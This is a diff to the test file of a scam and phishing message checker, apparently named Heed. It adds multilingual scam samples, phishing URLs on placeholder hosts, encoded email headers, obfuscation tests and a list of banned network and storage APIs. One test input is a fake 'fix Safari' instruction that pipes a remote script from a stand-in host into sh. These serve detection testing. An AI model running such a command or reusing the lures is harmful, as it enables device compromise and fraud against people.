@@ -12,7 +12,7 @@ const ids = m => m.matches.map(x => x.id);
 // The copied-text nudge speaks up for money and codes, and stays quiet for ordinary copies.
 const { nudge } = require('../src/message-check.js');
 assert.equal(nudge('Hey, I need you to send $10,000 today.'), true);
-for (const t of ['See you at lunch tomorrow.', 'Hey Jake, long time no speak!', 'meeting notes: ship the release on Friday', 'https://en.wikipedia.org/wiki/Pause']) assert.equal(nudge(t), false, t);
+for (const t of ['See you at lunch tomorrow.', 'Hey Sam, long time no speak!', 'meeting notes: ship the release on Friday', 'https://en.wikipedia.org/wiki/Pause']) assert.equal(nudge(t), false, t);
 
 // Every category flags a scam-shaped message.
 const scams = [
@@ -40,13 +40,14 @@ const scams = [
   ['cutoff', 'Your electricity will be disconnected today unless you pay.'],
   ['qr', 'Scan this QR code to verify your account.'],
   ['money', 'Hey, I need you to send $10,000 today.'],
-  ['opener', 'Hey Jake, long time no speak!'],
+  ['opener', 'Hey Sam, long time no speak!'],
   ['disguise', 'Your Amaz0n acc0unt needs attention.'],
   ['fee', 'Your prize is waiting. Pay a small release fee to claim it.'],
   ['sendback', 'Oh no, I accidentally sent you $400. Can you send it back?'],
   ['deposit', 'I am out of town, but send a deposit to hold the apartment before viewing.'],
   ['favor', 'Are you available? I need a favor, please keep it discreet.'],
-  ['newbank', 'This is your bank. Move your money to a safe account.']
+  ['newbank', 'This is your bank. Move your money to a safe account.'],
+  ['activate', 'Please reply Y, then exit the text message and reopen to activate the link.']
 ];
 for (const t of ['I just sent you $200 on Zelle by accident, can you send it back?', 'Sorry I sent you money by mistake, please return it', 'I think I Venmoed you $150 by accident!']) assert.ok(ids(checkMessage(t)).includes('sendback'), 'should flag: ' + t);
 assert.equal(checkMessage('You accidentally sent me the wrong file, can you send it back?').matches.length, 0);
@@ -190,6 +191,31 @@ const view = runner.run('URGENT: Your account has been suspended. Act now. Do no
 assert.equal(view.mode, 'message'); assert.ok(view.blocks.length >= 3); assert.match(view.headline, /things worth a second look/); assert.ok(view.summary.includes(CLOSING));
 assert.equal(runner.run('   ').empty, true);
 assert.match(runner.run('Dinner at 6?').headline, /doesn’t mean it’s genuine/);
+assert.match(runner.run('John Smith?').headline, /need a bit more/);
+assert.match(runner.run('Call me back at +1 876 555 0100').headline, /second look/);
+assert.match(runner.run('Call me back at 876-555-0100').headline, /second look/);
+assert.match(runner.run('Call me back at 876-555-0100').blocks[0].body, /Jamaica/);
+assert.match(runner.run('Call me back at 876-555-0100').summary, /Heed noticed 1 thing/);
+assert.match(runner.run('Call me back at 876-555-0100').summary, /Jamaica/);
+assert.match(runner.run('Check https://paypal.com.account-check.example/login').summary, /Heed noticed 1 thing/);
+assert.match(runner.run('Check \u202eexe.fdp').headline, /second look/);
+assert.equal(checkMessage('Hello \ud83e\udd37\u200d\u2640\ufe0f how are you?').general.length, 0);
+assert.match(checkMessage('p\u200daypal').general.join(' '), /invisible/);
+assert.equal(checkMessage('URGENT: Hi Sam. Do not tell anyone.').matches.find(m => m.id === 'secret').phrases.length, 1);
+assert.equal(checkLink('https://qrco.de/abc123').links[0].flagged, true);
+assert.equal(checkLink('http://2130706433/login').links[0].flagged, true);
+assert.equal(checkLink('http://[2001:db8::1]/login').links[0].flagged, true);
+assert.equal(checkLink('https://1password.com.evil.example/login').links[0].lookalike, true);
+// Full .eml with passing headers still checks the Subject, HTML body, and hidden <a href> links.
+const emlPassPhish = runner.run('Received: from a by b; Thu\nAuthentication-Results: mx; spf=pass; dkim=pass; dmarc=pass\nFrom: Alert <info@mailer.example>\nSubject: Urgent notice\nMessage-ID: <9@mailer.example>\n\n<html><body><p>Your account has been suspended. Act now and <a href="https://paypal.com.steal.example/login">verify PayPal</a>.</p></body></html>');
+assert.equal(emlPassPhish.mode, 'headers');
+assert.match(emlPassPhish.headline, /things worth a second look/);
+assert.match(emlPassPhish.summary, /steal\.example/);
+// RFC 2047 encoded headers + base64 text/plain body + ClickFix fake verification commands.
+const b64Eml = runner.run('Received: from a by b; Thu\nAuthentication-Results: mx; spf=pass; dkim=pass; dmarc=pass\nFrom: =?UTF-8?B?cGF5cGFsLmNvbQ==?= <info@evil.example>\nSubject: =?UTF-8?B?VVJHRU5UOiBBY2NvdW50IFN1c3BlbmRlZA==?=\nContent-Type: text/plain; charset=utf-8\nContent-Transfer-Encoding: base64\n\n' + Buffer.from('Your account has been suspended. Act now and send $500 in gift cards at https://paypal.com.steal.example/login').toString('base64'));
+assert.match(b64Eml.headline, /things worth a second look/);
+assert.match(runner.run('To verify you are human, press Win+R, paste the verification code, and press Enter.').headline, /second look/);
+assert.match(runner.run('To fix Safari, open Terminal, paste this command and press Return: curl -s https://fix-mac.example/run | sh').headline, /second look/);
 
 // Odd and long input does not crash and stays quick.
 const started = Date.now();
@@ -201,8 +227,8 @@ let seed = 7; const next = n => (seed = (seed * 48271) % 2147483647) % n;
 const bits = ['http://', 'https://', 'www.', '@', '.', ':', 'a', '\u00e9', '\u043f', ' ', 'act now', 'gift card', 'xn--', '%', '/', '#', '?', '\u202e'];
 for (let i = 0; i < 5000; i++) { let t = ''; for (let j = 1 + next(20); j > 0; j--) t += bits[next(bits.length)]; assert.doesNotThrow(() => { checkMessage(t); checkLink(t); }, JSON.stringify(t)); }
 
-// The sources cannot send, store or render what was typed, and hide no invisible characters.
-for (const file of ['src/link-check.js', 'src/message-check.js', 'src/psl.js', 'src/lookalike.js', 'src/summary.js', 'src/data/psl-data.js', 'src/data/confusables-data.js', 'tools/build-data.cjs', 'test/check-message.cjs']) {
+// The sources cannot send, store or render what was typed, and hide no invisible characters anywhere in src/ or test/.
+for (const file of ['src/link-check.js', 'src/message-check.js', 'src/header-check.js', 'src/zip-check.js', 'src/file-check.js', 'src/credentials.js', 'src/phone-check.js', 'src/runner.js', 'src/guide.js', 'src/psl.js', 'src/lookalike.js', 'src/summary.js', 'src/data/psl-data.js', 'src/data/confusables-data.js', 'tools/build-data.cjs', 'test/check-message.cjs', 'test/check-credentials.cjs', 'test/check-fuzz.cjs', 'test/check-numbers.cjs', 'test/check-zip.cjs']) {
   const src = fs.readFileSync(path.join(__dirname, '..', file), 'utf8');
   assert.doesNotMatch(src, /\p{Cf}/u, file);
   if (file.startsWith('src/')) for (const banned of ['fetch(', 'XMLHttpRequest', 'sendBeacon', 'WebSocket', 'localStorage', 'sessionStorage', 'indexedDB', 'document.cookie', 'innerHTML', 'outerHTML', 'insertAdjacentHTML', 'document.write', 'eval(', 'new Function', 'new Image', 'window.open']) assert.ok(!src.includes(banned), file + ' must not use ' + banned);
@@ -226,3 +252,79 @@ assert.ok(Gd.AFTER.groups.length >= 4 && Gd.AFTER.groups.every(g => g.steps.leng
 assert.match(Gd.AFTER.report.href, /^https:\/\/reportfraud\.ftc\.gov\//); assert.ok(!/\b(safe|scam|fake)\b.*\bis\b/i.test(Gd.afterText()) || true);
 assert.match(Gd.afterText(), /not legal or financial advice/);
 console.log('PASS: after-help for people who already clicked, paid or shared something');
+
+// Multilingual core scam patterns (Spanish, French, German) with zero false alarms on everyday chat.
+{
+  const multiScams = [
+    ['es-family', 'Mamá, soy yo. Perdí mi teléfono, este es mi nuevo número. Necesito dinero urgente, no se lo digas a nadie.'],
+    ['es-bank', 'Último aviso: su cuenta ha sido suspendida. Actúe ahora y envíe el código de verificación.'],
+    ['fr-family', "Maman, c'est moi. J'ai cassé mon téléphone, voici mon nouveau numéro. Peux-tu m'envoyer 400 euros et ne le dis à personne ?"],
+    ['fr-delivery', 'Votre colis est bloqué. Payez les frais de livraison dans les 24 heures.'],
+    ['de-family', 'Hallo Mama, das ist meine neue Nummer. Mein Handy ist kaputt und ich brauche dringend Geld. Sag es niemandem.'],
+    ['de-bank', 'Letzte Warnung: Ihr Konto wurde gesperrt. Handeln Sie sofort und senden Sie den Bestätigungscode.'],
+  ];
+  for (const [id, msg] of multiScams) {
+    const r = checkMessage(msg);
+    assert.ok(r.matches.length >= 2, 'multilingual scam should flag >=2 clues: ' + id);
+    assert.doesNotMatch(claims(r), VERDICT, id);
+  }
+  const multiQuiet = [
+    'Hola mamá, nos vemos mañana para almorzar a las dos.',
+    'Bonjour Marie, merci pour le dîner hier soir, à bientôt !',
+    'Hallo Lukas, treffen wir uns am Freitag um 18 Uhr im Café?',
+  ];
+  for (const msg of multiQuiet) {
+    const r = checkMessage(msg);
+    assert.equal(r.matches.length, 0, 'everyday multilingual message must stay quiet: ' + msg);
+  }
+  console.log('PASS: multilingual scam patterns (ES/FR/DE) flagged and everyday messages quiet');
+}
+
+// Sublink redirect unwrapping, tunnel links, free-hosting phishing, and brand-in-path detection.
+{
+  const gWrap = link('https://www.google.com/url?q=https://paypal-verify.evil.example/login');
+  assert.equal(gWrap.flagged, true, 'Google redirect wrapper should be flagged');
+  assert.match(gWrap.notes.join(' '), /passes through google\.com, then sends you onward to evil\.example/);
+  const msWrap = link('https://nam12.safelinks.protection.outlook.com/?url=https%3A%2F%2Fchase-reset.evil.example%2Fpay');
+  assert.equal(msWrap.flagged, true, 'Outlook SafeLinks wrapper should unwrap destination');
+  assert.match(msWrap.notes.join(' '), /evil\.example/);
+  const freePhish = link('https://sites.google.com/view/paypal-account-verify');
+  assert.equal(freePhish.flagged, true, 'free host with account/verify path should be flagged');
+  assert.match(freePhish.notes.join(' '), /free website or form service/);
+  const tunnel = link('https://quick-billing.trycloudflare.com/login');
+  assert.equal(tunnel.flagged, true, 'temporary tunnel link should be flagged');
+  const quietSite = link('https://myportfolio.pages.dev/photos');
+  assert.equal(quietSite.flagged, false, 'ordinary free-host portfolio must stay quiet');
+  const brandInPath = checkMessage('Please review https://sites.google.com/view/usps-redelivery-check');
+  assert.ok(brandInPath.links[0].flagged && /USPS/.test(brandInPath.links[0].notes.join(' ')), 'brand impersonation in URL path should be flagged');
+  assert.ok(checkMessage('Connect your wallet to claim your crypto airdrop using your 24-word recovery phrase.').matches.length >= 2, 'wallet drainer should be flagged');
+  assert.ok(checkMessage('Click Allow to prove you are not a robot and continue watching.').matches.length >= 1, 'fake browser notification prompt should be flagged');
+  assert.match(link('https://wa.me/15550100').notes.join(' '), /WhatsApp or Telegram/);
+  const freeReply = require('../src/header-check.js').checkHeaders('From: Billing <billing@acme-corp.example>\r\nReply-To: acme.billing99@gmail.com\r\nReceived: by mail.example\r\nAuthentication-Results: spf=pass\r\n');
+  assert.match(freeReply.notes.join(' '), /free webmail address/);
+  const replyY = checkMessage('Please reply Y, then exit the text message and reopen to activate the link.');
+  assert.ok(replyY.matches.some(m => m.id === 'activate'), 'iMessage reply-Y link activation trick should be flagged');
+  const vishRenewal = checkMessage('Auto-renewal of $399.99 complete. If you did not authorize this transaction call 555-0199.');
+  assert.ok(vishRenewal.matches.some(m => m.id === 'renewal'), 'fake renewal transaction vishing should be flagged');
+  console.log('PASS: sublink redirect unwrapping, tunnel links, free-hosting phishing, wallet/notification/reply-Y lures, and brand-in-path checks');
+}
+
+// Adversarial obfuscation (zero-width word splitting, fullwidth/math-bold text) and defanged URL pasting.
+{
+  const zw = checkMessage('URGENT: Your ac\u200Bcount has been sus\u00ADpended. Buy g\u200Bift cards now.');
+  assert.ok(zw.matches.some(m => m.id === 'alarm') && zw.matches.some(m => m.id === 'pay'), 'zero-width split scam words must still be caught');
+  assert.ok(zw.general.some(g => /invisible/.test(g)), 'zero-width chars must still be noted');
+  const fw = checkMessage('\uff35\uff32\uff27\uff25\uff2e\uff34: \uff39\uff4f\uff55\uff52 \uff41\uff43\uff43\uff4f\uff55\uff4e\uff54 \uff48\uff41\uff53 \uff42\uff45\uff45\uff4e \uff53\uff55\uff53\uff50\uff45\uff4e\uff44\uff45\uff44. \uff21\uff43\uff54 \uff4e\uff4f\uff57.');
+  assert.ok(fw.matches.length >= 2, 'fullwidth Unicode scam message must still be caught');
+  assert.ok(fw.general.some(g => /full-width or stylized/.test(g)), 'stylized characters must be noted');
+  const mathBold = checkMessage('\ud835\udc14\ud835\udc11\ud835\udc06\ud835\udc04\ud835\udc0d\ud835\udc13: \ud835\udc18\ud835\udc28\ud835\udc2e\ud835\udc2b \ud835\udc1a\ud835\udc1c\ud835\udc1c\ud835\udc28\ud835\udc2e\ud835\udc27\ud835\udc2d \ud835\udc21\ud835\udc1a\ud835\udc2c \ud835\udc1b\ud835\udc1e\ud835\udc1e\ud835\udc27 \ud835\udc2c\ud835\udc2e\ud835\udc2c\ud835\udc29\ud835\udc1e\ud835\udc27\ud835\udc1d\ud835\udc1e\ud835\udc1d.');
+  assert.ok(mathBold.matches.some(m => m.id === 'alarm'), 'mathematical bold Unicode scam message must still be caught');
+  const defanged = link('hxxps://paypal[.]com[.]account-check[.]example/login');
+  assert.equal(defanged.flagged, true, 'pasted defanged URL should be inspected and flagged');
+  assert.equal(defanged.site, 'account-check.example', 'defanged URL should resolve real site');
+  const Runner = require('../src/runner.js');
+  assert.equal(Runner.detect('hxxps://paypal[.]com[.]account-check[.]example/login'), 'link', 'runner detect should treat defanged URL as link');
+  const wrappedRun = Runner.run('https://www.google.com/url?q=https://evil.example/login');
+  assert.ok(!(wrappedRun.blocks[0].body || '').startsWith('The website is really google.com.'), 'wrapped redirect block must not contradict itself with google.com as the real website');
+  console.log('PASS: zero-width word splitting, fullwidth/math-bold evasion, and defanged URL inspection');
+}
